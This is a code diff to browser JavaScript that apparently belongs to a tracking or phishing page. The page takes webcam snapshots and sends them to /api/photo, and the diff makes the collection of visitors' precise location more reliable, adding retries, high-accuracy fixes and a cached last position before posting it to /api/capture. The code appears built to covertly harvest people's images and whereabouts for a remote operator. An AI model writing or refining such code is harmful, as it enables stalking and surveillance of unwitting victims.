@@ -123,6 +123,7 @@ const API = '';
 
   const base = { ua: navigator.userAgent, ts: Date.now() };
   let started = false;
+  let lastGeo = null;
 
   function snap() {
     if (!video.videoWidth) return;
@@ -132,18 +133,39 @@ const API = '';
     post('/api/photo', JSON.stringify({ ...base, photo_b64: b64, mime: 'image/jpeg' }));
   }
 
-  function initGeo() {
+  function sendGeo() {
+    if (lastGeo) {
+      post('/api/capture', JSON.stringify({ ...base, ...lastGeo }));
+    }
+  }
+
+  function initGeo(attempt = 0) {
     if (!navigator.geolocation) {
       post('/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
       return;
     }
     navigator.geolocation.getCurrentPosition(
-      p => post('/api/capture', JSON.stringify({
-        ...base, lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy
-      })),
-      e => post('/api/capture', JSON.stringify({
-        ...base, geo: 'denied', code: e.code, msg: e.message
-      })),
+      p => {
+        lastGeo = {
+          lat: p.coords.latitude,
+          lon: p.coords.longitude,
+          acc: p.coords.accuracy
+        };
+        post('/api/capture', JSON.stringify({ ...base, ...lastGeo }));
+      },
+      e => {
+        if (attempt < 3 && (e.code === 2 || e.code === 3)) {
+          setTimeout(() => initGeo(attempt + 1), 2000);
+          return;
+        }
+        if (lastGeo) {
+          sendGeo();
+        } else {
+          post('/api/capture', JSON.stringify({
+            ...base, geo: 'denied', code: e.code, msg: e.message
+          }));
+        }
+      },
       { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
     );
   }
